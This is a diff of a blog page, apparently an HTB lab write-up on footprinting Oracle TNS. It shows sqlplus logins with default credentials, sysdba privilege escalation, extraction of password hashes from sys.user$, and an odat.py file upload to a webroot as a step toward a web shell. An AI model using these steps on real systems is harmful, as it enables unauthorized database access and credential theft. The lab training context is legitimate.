+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sqlplus -v</span>
 
 SQL*Plus: Release 19.0.0.0.0 - Production
 Version 19.6.0.0.0
-</code></pre>
-<h3>SQLplus - Log In</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sqlplus scott/tiger@10.129.204.235/XE
+</code></pre></div>
+<h3 id="sqlplus-log-in">SQLplus - Log In<a class="anchor" href="#sqlplus-log-in" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sqlplus scott/tiger@10.129.204.235/XE</span>
 
 SQL*Plus: Release 19.0.0.0.0 - Production
 Version 19.6.0.0.0
@@ -526,11 +533,11 @@ ORA-28002: the password will expire within 7 days
 Connected to:
 Oracle Database 11g Express Edition Release 11.2.0.2.0 - 64bit Production
 
-SQL&gt;
-</code></pre>
+<span class="tok-prompt">SQL&gt;</span><span class="tok-cmd"></span>
+</code></pre></div>
 <p>There are many SQLplus commands that we can use to enumerate the database manually. For example, we can list all available tables in the current database or show us the privileges of the current user like the following:</p>
-<h3>Oracle RDBMS - Interaction</h3>
-<pre><code class="language-shell">SQL&gt; select table_name from all_tables;
+<h3 id="oracle-rdbms-interaction">Oracle RDBMS - Interaction<a class="anchor" href="#oracle-rdbms-interaction" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">SQL&gt;</span><span class="tok-cmd"> select table_name from all_tables;</span>
 
 TABLE_NAME
 ------------------------------
@@ -544,18 +551,18 @@ HELP
 &lt;SNIP&gt;
 
 
-SQL&gt; select * from user_role_privs;
+<span class="tok-prompt">SQL&gt;</span><span class="tok-cmd"> select * from user_role_privs;</span>
 
 USERNAME                       GRANTED_ROLE                   ADM DEF OS_
 ------------------------------ ------------------------------ --- --- ---
 SCOTT                          CONNECT                        NO  YES NO
 SCOTT                          RESOURCE                       NO  YES NO
-</code></pre>
+</code></pre></div>
 <p>Here, the user <code>scott</code> has no administrative privileges. However, we can try using this account to log in as the System Database Admin (<code>sysdba</code>), giving us higher privileges. This is possible when the user <code>scott</code> has the appropriate privileges typically granted by the database administrator or used by the administrator him/herself.</p>
-<h3>Oracle RDBMS - Database Enumeration</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sqlplus scott/tiger@10.129.204.235/XE as sysdba
+<h3 id="oracle-rdbms-database-enumeration">Oracle RDBMS - Database Enumeration<a class="anchor" href="#oracle-rdbms-database-enumeration" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sqlplus scott/tiger@10.129.204.235/XE as sysdba</span>
 
-SQL&gt; select * from user_role_privs;
+<span class="tok-prompt">SQL&gt;</span><span class="tok-cmd"> select * from user_role_privs;</span>
 
 USERNAME                       GRANTED_ROLE                   ADM DEF OS_
 ------------------------------ ------------------------------ --- --- ---
@@ -569,10 +576,10 @@ SYS                            DATAPUMP_IMP_FULL_DATABASE     YES YES NO
 SYS                            DBA                            YES YES NO
 
 &lt;SNIP&gt;
-</code></pre>
+</code></pre></div>
 <p>We can follow many approaches once we get access to an Oracle database. It highly depends on the information we have and the entire setup. From this point, we could retrieve the password hashes from the <code>sys.user$</code> and try to crack them offline. The query for this would look like the following:</p>
-<h3>Oracle RDBMS - Extract Password Hashes</h3>
-<pre><code class="language-shell">SQL&gt; select name, password from sys.user$;
+<h3 id="oracle-rdbms-extract-password-hashes">Oracle RDBMS - Extract Password Hashes<a class="anchor" href="#oracle-rdbms-extract-password-hashes" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">SQL&gt;</span><span class="tok-cmd"> select name, password from sys.user$;</span>
 
 NAME                           PASSWORD
 ------------------------------ ------------------------------
@@ -585,9 +592,9 @@ SYSTEM                         B5073FE1DE351687
 OUTLN                          4A3BA55E08595C81
 
 &lt;SNIP&gt;
-</code></pre>
+</code></pre></div>
 <p>Another option is to upload a web shell to the target. However, this requires the server to run a web server, and we need to know the exact location of the root directory for the webserver. If we know what type of system we are dealing with, we can try the default paths, which are:</p>
-<table>
+<div class="table-wrap"><table>
 <thead>
 <tr>
 <th><strong>OS</strong></th>
@@ -602,42 +609,62 @@ OUTLN                          4A3BA55E08595C81
 <td>Windows</td>
 <td><code>C:\inetpub\wwwroot</code></td>
 </tr>
-</tbody></table>
-<h3>Oracle RDBMS - File Upload</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ echo &quot;Oracle File Upload Test&quot; &gt; testing.txt
-aymane0x90@htb[/htb]$ ./odat.py utlfile -s 10.129.204.235 -d XE -U scott -P tiger --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt
+</tbody></table></div>
+<h3 id="oracle-rdbms-file-upload">Oracle RDBMS - File Upload<a class="anchor" href="#oracle-rdbms-file-upload" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> echo &quot;Oracle File Upload Test&quot; &gt; testing.txt</span>
+<span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> ./odat.py utlfile -s 10.129.204.235 -d XE -U scott -P tiger --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt</span>
 
 [1] (10.129.204.235:1521): Put the ./testing.txt local file in the C:\inetpub\wwwroot folder like testing.txt on the 10.129.204.235 server
 [+] The ./testing.txt file was created on the C:\inetpub\wwwroot directory on the 10.129.204.235 server like the testing.txt file
-</code></pre>
+</code></pre></div>
 <p>Finally, we can test if the file upload approach worked with <code>curl</code>. We will use a <code>GET http://&lt;IP&gt;</code> request, or we can visit via browser.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -X GET http://10.129.204.235/testing.txt
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -X GET http://10.129.204.235/testing.txt</span>
 
 Oracle File Upload Test
-</code></pre>
+</code></pre></div>
 
-    </article>
-
-  <nav class="series">
-    <p class="prompt">$ ls ~/series/footprinting-services</p>
-    <ul>
-      <li><a href="nfs.html">Footprinting NFS</a></li>
-      <li><a href="ftp.html">Footprinting FTP</a></li>
-      <li><a href="dns.html">Footprinting DNS</a></li>
-      <li><a href="smtp.html">Footprinting SMTP</a></li>
-      <li><a href="imap-pop3.html">Footprinting IMAP / POP3</a></li>
-      <li><a href="snmp.html">Footprinting SNMP</a></li>
-      <li><a href="mysql.html">Footprinting MySQL</a></li>
-      <li><a href="mssql.html">Footprinting MSSQL</a></li>
-      <li class="current">Footprinting Oracle TNS &lt;- you are here</li>
-      <li><a href="ipmi.html">Footprinting IPMI</a></li>
-      <li><a href="windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
-      <li><a href="linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
-    </ul>
-  </nav>
-
-  </main>
-
-  <script src="/post.js?v=f8c0f41403"></script>
+        </article>
+      <footer class="doc-foot">
+        <p class="doc-tags">Topics: <span>htb</span><span>footprinting</span><span>oracle</span><span>tns</span><span>database</span><span>odat</span><span>sqlplus</span><span>enumeration</span></p>
+        <nav class="pager" aria-label="Footprinting Services">
+          <a class="pager-prev" href="/mssql.html" rel="prev"><small>← Previous</small><span>Footprinting MSSQL</span></a>
+          <a class="pager-next" href="/ipmi.html" rel="next"><small>Next →</small><span>Footprinting IPMI</span></a>
+        </nav>
+        <details class="series-list">
+          <summary>All 12 posts in Footprinting Services</summary>
+          <ol>
+            <li><a href="/nfs.html">Footprinting NFS</a></li>
+            <li><a href="/ftp.html">Footprinting FTP</a></li>
+            <li><a href="/dns.html">Footprinting DNS</a></li>
+            <li><a href="/smtp.html">Footprinting SMTP</a></li>
+            <li><a href="/imap-pop3.html">Footprinting IMAP / POP3</a></li>
+            <li><a href="/snmp.html">Footprinting SNMP</a></li>
+            <li><a href="/mysql.html">Footprinting MySQL</a></li>
+            <li><a href="/mssql.html">Footprinting MSSQL</a></li>
+            <li><span aria-current="page">Footprinting Oracle TNS</span></li>
+            <li><a href="/ipmi.html">Footprinting IPMI</a></li>
+            <li><a href="/windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
+            <li><a href="/linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
+          </ol>
+        </details>
+      </footer>
+      </div>
+    </main>
+  </div>
+  <footer class="site-footer">
+    <div class="site-footer-inner">
+      <div class="footer-id">
+        <strong>Aymane Elouafi</strong>
+        <p>Cybersecurity Engineer. Notes, write-ups and live projects on offensive and defensive security.</p>
+      </div>
+      <nav class="footer-links" aria-label="Elsewhere">
+        <a href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+        <a href="https://profile.hackthebox.com/profile/019fc7ef-cecd-73b9-839f-3b4b881896dc" target="_blank" rel="noopener">Hack The Box</a>
+      </nav>
+      <p class="footer-fine">© 2026 Aymane Elouafi. Written in Markdown, built with a small Node script, synced from GitHub.</p>
+    </div>
+  </footer>
+  <script src="/post.js?v=62364b4f85"></script>
 </body>
 </html>
